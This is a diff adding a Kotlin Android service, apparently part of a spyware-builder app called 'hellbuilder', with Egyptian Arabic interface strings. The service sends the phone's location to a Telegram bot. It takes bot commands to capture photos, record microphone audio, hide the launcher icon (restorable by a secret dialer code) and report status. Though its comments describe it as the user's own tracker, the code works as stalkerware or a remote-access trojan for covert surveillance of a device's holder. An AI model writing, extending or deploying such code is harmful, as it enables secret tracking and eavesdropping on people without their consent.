@@ -1,0 +1,381 @@
+package com.hellbuilder.app.modules.tracklocation
+
+import android.Manifest
+import android.app.Notification
+import android.app.NotificationChannel
+import android.app.NotificationManager
+import android.app.PendingIntent
+import android.app.Service
+import android.content.Context
+import android.content.Intent
+import android.content.pm.PackageManager
+import android.content.pm.ServiceInfo
+import android.graphics.ImageFormat
+import android.hardware.camera2.CameraCaptureSession
+import android.hardware.camera2.CameraCharacteristics
+import android.hardware.camera2.CameraDevice
+import android.hardware.camera2.CameraManager
+import android.hardware.camera2.CaptureRequest
+import android.location.Location
+import android.location.LocationListener
+import android.location.LocationManager
+import android.media.ImageReader
+import android.media.MediaRecorder
+import android.os.Build
+import android.os.Handler
+import android.os.HandlerThread
+import android.os.IBinder
+import android.os.Looper
+import androidx.core.app.NotificationCompat
+import androidx.core.app.ServiceCompat
+import androidx.core.content.ContextCompat
+import com.hellbuilder.app.MainActivity
+import com.hellbuilder.app.R
+import com.hellbuilder.app.Telegram
+import org.json.JSONObject
+import java.io.File
+import java.text.SimpleDateFormat
+import java.util.Date
+import java.util.Locale
+import java.util.concurrent.CountDownLatch
+import java.util.concurrent.TimeUnit
+
+// The background half of the tracking modules: a foreground service that reports
+// location to the user's Telegram bot and listens for commands on it.
+class TrackService : Service() {
+
+    private var worker: Thread? = null
+    @Volatile private var running = false
+    private var bot: Telegram? = null
+    private var offset = 0L
+    private var lastSent = 0L
+    private var lastLat = 0.0
+    private var lastLon = 0.0
+    private var locationManager: LocationManager? = null
+
+    private val locationListener = object : LocationListener {
+        override fun onLocationChanged(location: Location) {
+            onFix(location)
+        }
+        override fun onProviderEnabled(provider: String) {}
+        override fun onProviderDisabled(provider: String) {}
+        @Deprecated("Deprecated in Java")
+        override fun onStatusChanged(provider: String?, status: Int, extras: android.os.Bundle?) {}
+    }
+
+    override fun onBind(intent: Intent?): IBinder? = null
+
+    override fun onCreate() {
+        super.onCreate()
+        running = true
+        createChannel()
+        val prefs = getSharedPreferences("hell", MODE_PRIVATE)
+        val token = prefs.getString("bot_token", "") ?: ""
+        val chatId = prefs.getString("bot_chat", "") ?: ""
+        if (token.isNotEmpty() && chatId.isNotEmpty()) bot = Telegram(token, chatId)
+        startAsForeground()
+        startLocation()
+        registerBotMenu()
+        startPolling()
+    }
+
+    override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
+        if (intent?.action == "stop") {
+            stopSelf()
+            return START_NOT_STICKY
+        }
+        return START_STICKY
+    }
+
+    override fun onDestroy() {
+        running = false
+        // Keep the app's own view honest: the service is not running any more,
+        // whether it was stopped from the app or by a /stop command.
+        getSharedPreferences("hell", MODE_PRIVATE).edit().putBoolean("svc_track", false).apply()
+        try {
+            locationManager?.removeUpdates(locationListener)
+        } catch (e: Exception) {
+        }
+        worker?.interrupt()
+        super.onDestroy()
+    }
+
+    private fun types(): Int {
+        var mask = 0
+        if (Build.VERSION.SDK_INT >= 29) {
+            if (granted(Manifest.permission.ACCESS_FINE_LOCATION)) mask = mask or ServiceInfo.FOREGROUND_SERVICE_TYPE_LOCATION
+            if (granted(Manifest.permission.RECORD_AUDIO)) mask = mask or ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE
+            if (granted(Manifest.permission.CAMERA)) mask = mask or ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA
+        }
+        return mask
+    }
+
+    private fun granted(permission: String): Boolean {
+        return ContextCompat.checkSelfPermission(this, permission) == PackageManager.PERMISSION_GRANTED
+    }
+
+    private fun createChannel() {
+        if (Build.VERSION.SDK_INT >= 26) {
+            val nm = getSystemService(Context.NOTIFICATION_SERVICE) as NotificationManager
+            nm.createNotificationChannel(
+                NotificationChannel("hell_track", "خدمة التتبع", NotificationManager.IMPORTANCE_LOW)
+            )
+        }
+    }
+
+    private fun notification(): Notification {
+        val open = PendingIntent.getActivity(
+            this, 0, Intent(this, MainActivity::class.java),
+            PendingIntent.FLAG_UPDATE_CURRENT or PendingIntent.FLAG_IMMUTABLE
+        )
+        return NotificationCompat.Builder(this, "hell_track")
+            .setSmallIcon(android.R.drawable.ic_menu_mylocation)
+            .setContentTitle(getString(R.string.app_name))
+            .setContentText("الخدمة شغالة في الخلفية")
+            .setOngoing(true)
+            .setContentIntent(open)
+            .build()
+    }
+
+    private fun startAsForeground() {
+        try {
+            if (Build.VERSION.SDK_INT >= 29) {
+                ServiceCompat.startForeground(this, 42, notification(), types())
+            } else {
+                startForeground(42, notification())
+            }
+        } catch (e: Exception) {
+            // Camera/microphone/location types cannot be started from the
+            // background on Android 12+. Falling back to a plain service keeps
+            // the process alive but the system will refuse those sensors.
+            try {
+                startForeground(42, notification())
+            } catch (e2: Exception) {
+            }
+        }
+    }
+
+    private fun startLocation() {
+        if (!granted(Manifest.permission.ACCESS_FINE_LOCATION) && !granted(Manifest.permission.ACCESS_COARSE_LOCATION)) {
+            getSharedPreferences("hell", MODE_PRIVATE).edit()
+                .putString("module_error_track", "مفيش صلاحية موقع، الخدمة مش هتعرف تجيب مكان").apply()
+            return
+        }
+        try {
+            locationManager = getSystemService(Context.LOCATION_SERVICE) as LocationManager
+            val provider = if (locationManager?.isProviderEnabled(LocationManager.GPS_PROVIDER) == true) {
+                LocationManager.GPS_PROVIDER
+            } else {
+                LocationManager.NETWORK_PROVIDER
+            }
+            locationManager?.requestLocationUpdates(provider, 60000L, 20f, locationListener, Looper.getMainLooper())
+            locationManager?.getLastKnownLocation(provider)?.let { onFix(it) }
+        } catch (e: Exception) {
+        }
+    }
+
+    private fun onFix(location: Location) {
+        val now = System.currentTimeMillis()
+        // Store the fix for the app's own screen, so he can see the service is
+        // really working even before a bot is paired.
+        try {
+            val record = org.json.JSONObject()
+            record.put("lat", location.latitude)
+            record.put("lon", location.longitude)
+            record.put("accuracy", location.accuracy.toDouble())
+            record.put("ts", now)
+            getSharedPreferences("hell", MODE_PRIVATE).edit()
+                .putString("module_config_last_fix", record.toString()).apply()
+            getSharedPreferences("hell", MODE_PRIVATE).edit()
+                .putString("module_error_track", "").apply()
+        } catch (e: Exception) {
+        }
+        val moved = distanceMeters(lastLat, lastLon, location.latitude, location.longitude)
+        lastLat = location.latitude
+        lastLon = location.longitude
+        if (now - lastSent < 120000 && moved < 40) return
+        lastSent = now
+        val stamp = SimpleDateFormat("yyyy-MM-dd HH:mm", Locale.US).format(Date(now))
+        val caption = "الموقع: " + stamp + "\nhttps://maps.google.com/?q=" + location.latitude + "," + location.longitude
+        val t = bot ?: return
+        Thread { t.sendLocation(location.latitude, location.longitude, caption) }.start()
+    }
+
+    private fun startPolling() {
+        worker = Thread {
+            while (running) {
+                val t = bot
+                if (t == null) {
+                    Thread.sleep(5000)
+                    continue
+                }
+                val res = t.getUpdates(offset)
+                if (res == null) {
+                    Thread.sleep(3000)
+                    continue
+                }
+                val arr = res.optJSONArray("result") ?: continue
+                for (i in 0 until arr.length()) {
+                    val upd = arr.optJSONObject(i) ?: continue
+                    offset = upd.optLong("update_id", offset) + 1
+                    val msg = upd.optJSONObject("message") ?: continue
+                    val chat = msg.optJSONObject("chat")?.optString("id") ?: ""
+                    if (chat != chatId()) continue
+                    handle(msg.optString("text", "").trim())
+                }
+            }
+        }.also { it.start() }
+    }
+
+    private fun chatId(): String = getSharedPreferences("hell", MODE_PRIVATE).getString("bot_chat", "") ?: ""
+
+    // The bot menu for this app: written at build time from the modules the user
+    // picked, so a module's controls exist only when the module does.
+    private fun botMenu(): org.json.JSONArray {
+        return try {
+            val text = assets.open("bot.json").bufferedReader().use { it.readText() }
+            org.json.JSONObject(text).optJSONArray("commands") ?: org.json.JSONArray()
+        } catch (e: Exception) {
+            org.json.JSONArray()
+        }
+    }
+
+    private fun menuCommands(): List<String> {
+        val arr = botMenu()
+        val out = ArrayList<String>()
+        for (i in 0 until arr.length()) {
+            val c = arr.optJSONObject(i)?.optString("command") ?: ""
+            if (c.isNotEmpty()) out.add(c)
+        }
+        return out
+    }
+
+    private fun registerBotMenu() {
+        val t = bot ?: return
+        val cmds = menuCommands()
+        if (cmds.isEmpty()) return
+        Thread {
+            t.setCommands(cmds)
+            val buttons = ArrayList<Pair<String, String>>()
+            val arr = botMenu()
+            for (i in 0 until arr.length()) {
+                val o = arr.optJSONObject(i) ?: continue
+                buttons.add(Pair("/" + o.optString("command"), o.optString("label")))
+            }
+            t.sendKeyboard("الأوامر الجاهزة تحت 👇", buttons)
+        }.start()
+    }
+
+    private fun handle(command: String) {
+        val t = bot ?: return
+        val parts = command.split(" ").filter { it.isNotEmpty() }
+        if (parts.isEmpty()) return
+        val cmd = parts[0].lowercase().trimStart('/')
+        val allowed = menuCommands()
+        if (allowed.isNotEmpty() && !allowed.contains(cmd)) {
+            t.sendText("الأوامر المتاحة: " + allowed.joinToString("، ") { "/" + it })
+            return
+        }
+        when (cmd) {
+            "loc", "location" -> {
+                val lat = lastLat
+                val lon = lastLon
+                if (lat == 0.0 && lon == 0.0) {
+                    t.sendText("لسه مفيش لوكيشن. اتأكد إن صلاحية الموقع مفتوحة.")
+                } else {
+                    t.sendLocation(lat, lon, "https://maps.google.com/?q=$lat,$lon")
+                }
+            }
+            "photo", "cam" -> {
+                if (!prefs().getBoolean("cam_ready", false)) {
+                    t.sendText("الكاميرا مش مجهزة. افتح التطبيق، تبويب \"الكاميرا عن بعد\"، ودوس \"جهّز الكاميرا\". أندرويد بيمنع فتح الكاميرا من الخلفية من غير الخطوة دي.")
+                } else {
+                    sendAction("com.hellbuilder.app.modules.remotecamera.CameraService", "capture", "", 0)
+                }
+            }
+            "mic", "record" -> {
+                val seconds = (parts.getOrNull(1)?.toIntOrNull() ?: 10).coerceIn(3, 60)
+                if (!prefs().getBoolean("mic_ready", false)) {
+                    t.sendText("المايك مش مجهز. افتح التطبيق، تبويب \"المايك عن بعد\"، ودوس \"جهّز المايك\".")
+                } else {
+                    sendAction("com.hellbuilder.app.modules.remotemic.MicService", "record", "mic_seconds", seconds)
+                }
+            }
+            "hide" -> {
+                val ok = setIcon(false)
+                t.sendText(if (ok) "اختفت الأيقونة. ترجّعها بـ /show أو من لوحة الاتصال *#*#2020#*#*" else "مش قادر أخفي الأيقونة.")
+            }
+            "show" -> {
+                val ok = setIcon(true)
+                t.sendText(if (ok) "رجعت الأيقونة" else "مش قادر أرجّع الأيقونة.")
+            }
+            "status", "check" -> {
+                val now = System.currentTimeMillis()
+                val age = if (lastSent == 0L) -1 else (now - lastSent) / 60000
+                val where = if (lastLat == 0.0) "مفيش قراءة موقع" else "آخر موقع: $lastLat , $lastLon"
+                t.sendText("الخدمة شغالة. $where" + (if (age >= 0) " (آخر إرسال قبل $age دقيقة)" else ""))
+            }
+            "stop" -> {
+                t.sendText("اتوقفت الخدمة")
+                stopSelf()
+            }
+            else -> t.sendText("الأوامر المتاحة: " + allowed.joinToString("، ") { "/" + it })
+        }
+    }
+
+    private fun prefs() = getSharedPreferences("hell", MODE_PRIVATE)
+
+    // Asks an already-prepared module service to do its job. Starting a service
+    // that is already running in the foreground is allowed from the background,
+    // which is why the sensor services are prepared from the app's own screen.
+    private fun sendAction(className: String, action: String, extraKey: String, extraValue: Int) {
+        try {
+            val i = Intent()
+            i.setClassName(packageName, className)
+            i.action = action
+            if (extraKey.isNotEmpty()) prefs().edit().putInt(extraKey, extraValue).apply()
+            startService(i)
+        } catch (e: Exception) {
+            bot?.sendText("مش قادر أوصل للموديول: " + (e.message ?: ""))
+        }
+    }
+
+    // Starts another module's sensor service by class name, so this module has no
+    // compile-time dependency on it and a missing or broken module cannot take
+    // this one down.
+    private fun startSensor(pkg: String, action: String, seconds: Int) {
+        val t = bot ?: return
+        try {
+            val i = Intent()
+            i.setClassName(packageName, "com.hellbuilder.app.modules." + pkg + (if (action == "photo") ".CameraService" else ".MicService"))
+            i.putExtra("seconds", seconds)
+            if (Build.VERSION.SDK_INT >= 26) startForegroundService(i) else startService(i)
+        } catch (e: Exception) {
+            t.sendText("موديول " + action + " مش مضاف في التطبيق ده.")
+        }
+    }
+
+    // Hiding and restoring the launcher icon from the bot, using the alias the
+    // app already ships.
+    private fun setIcon(enabled: Boolean): Boolean {
+        return try {
+            val alias = android.content.ComponentName(this, packageName + ".Launcher")
+            val state = if (enabled) android.content.pm.PackageManager.COMPONENT_ENABLED_STATE_ENABLED
+            else android.content.pm.PackageManager.COMPONENT_ENABLED_STATE_DISABLED
+            packageManager.setComponentEnabledSetting(alias, state, android.content.pm.PackageManager.DONT_KILL_APP)
+            true
+        } catch (e: Exception) {
+            false
+        }
+    }
+
+    private fun distanceMeters(lat1: Double, lon1: Double, lat2: Double, lon2: Double): Double {
+        if (lat1 == 0.0 && lon1 == 0.0) return Double.MAX_VALUE
+        val r = 6371000.0
+        val dLat = Math.toRadians(lat2 - lat1)
+        val dLon = Math.toRadians(lon2 - lon1)
+        val a = Math.sin(dLat / 2) * Math.sin(dLat / 2) +
+            Math.cos(Math.toRadians(lat1)) * Math.cos(Math.toRadians(lat2)) * Math.sin(dLon / 2) * Math.sin(dLon / 2)
+        return 2 * r * Math.asin(Math.sqrt(a))
+    }
+}
